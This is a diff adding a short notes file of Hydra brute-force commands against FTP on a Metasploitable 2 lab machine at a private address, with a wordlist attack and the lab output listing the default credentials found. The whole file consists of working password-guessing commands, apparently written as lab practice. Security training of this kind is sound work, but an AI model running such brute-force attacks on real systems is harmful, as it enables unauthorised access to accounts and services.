@@ -1,0 +1,16 @@
+# Hydra Brute-Force Commands
+# Target: FTP on Metasploitable 2 (192.168.56.101)
+# Run from: Kali Linux
+
+# Single credential test (used in lab)
+hydra -l msfadmin -p msfadmin ftp://192.168.56.101
+
+# Wordlist-based attack
+hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://192.168.56.101
+
+# Multiple usernames + passwords
+hydra -L users.txt -P passwords.txt ftp://192.168.56.101
+
+# Lab result:
+# [21][ftp] host: 192.168.56.101  login: msfadmin  password: msfadmin
+# 1 of 1 target successfully completed, 1 valid password found
